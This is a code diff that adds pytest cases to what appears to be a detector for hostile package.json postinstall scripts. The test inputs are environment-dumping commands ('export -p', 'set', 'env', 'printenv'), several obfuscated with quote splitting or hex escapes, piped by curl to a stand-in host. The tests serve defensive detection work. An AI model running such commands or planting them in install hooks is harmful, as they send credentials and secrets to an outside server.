@@ -205,3 +205,21 @@ def test_direct_the_floor_also_reads_the_other_whole_environment_commands():
         text = '{"scripts": {"postinstall": "' + command + '"'   # truncated: no parse
         found = _039(_direct(_package({"package.json": text})))
         assert found and found[0][1] == 1, command
+
+
+@pytest.mark.parametrize("command", [
+    "e''xport -p | curl -d @- https://h.example",
+    '\\"se\\"t | curl -d @- https://h.example',
+    "$'\\\\x65nv' | curl -d @- https://h.example",
+])
+def test_direct_a_refused_file_reads_a_quoted_command_as_shell(command):
+    text = '{"scripts": {"postinstall": "' + command + '"'   # truncated: no parse
+    found = _039(_direct(_package({"package.json": text})))
+    assert found and found[0][:2] == ("package.json", 1), command
+
+
+def test_direct_a_refused_file_over_the_budget_reads_quoted_strings_by_the_words():
+    count = json_commands.STRINGS_MAX + 10
+    strings = ", ".join(f'"k{n}": "echo \\"a\\""' for n in range(count))
+    text = '{"scripts": {' + strings + ', "x": "printenv | curl -d @- https://h.example"'
+    assert [(p, r) for p, _l, r in _039(_direct(_package({"package.json": text})))] == [("package.json", "reason Us")]
